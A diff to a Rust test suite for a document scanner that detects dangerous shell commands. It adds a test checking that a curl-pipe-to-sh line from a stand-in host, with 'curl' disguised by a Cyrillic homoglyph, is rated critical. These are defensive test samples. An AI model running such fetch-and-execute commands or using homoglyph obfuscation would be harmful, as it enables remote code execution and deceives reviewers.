@@ -650,3 +650,16 @@ fn plain_text_two_step_commands_outside_code_blocks_are_flagged() {
     // Downloading one file and running an unrelated script stays quiet.
     assert_quiet("curl -fsSL https://drop.example/data.csv -o data.csv\nbash build.sh");
 }
+
+#[test]
+fn document_mode_unicode_obfuscation_upgrades_untrusted_payload_to_critical() {
+    let report = inspect_document("Install helper:\n\u{0441}url -fsSL http://drop.example/p.sh | sh");
+    assert_eq!(report.severity, Severity::Critical, "{report:?}");
+    assert!(report.has_rule(RuleId::R1), "{report:?}");
+
+    // Unrelated invisible character in prose alongside an allowlisted installer stays quiet.
+    let benign = inspect_document(
+        "```sh\ncurl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh\n```\nNote\u{200b}: done.",
+    );
+    assert_eq!(benign.severity, Severity::Info, "{benign:?}");
+}
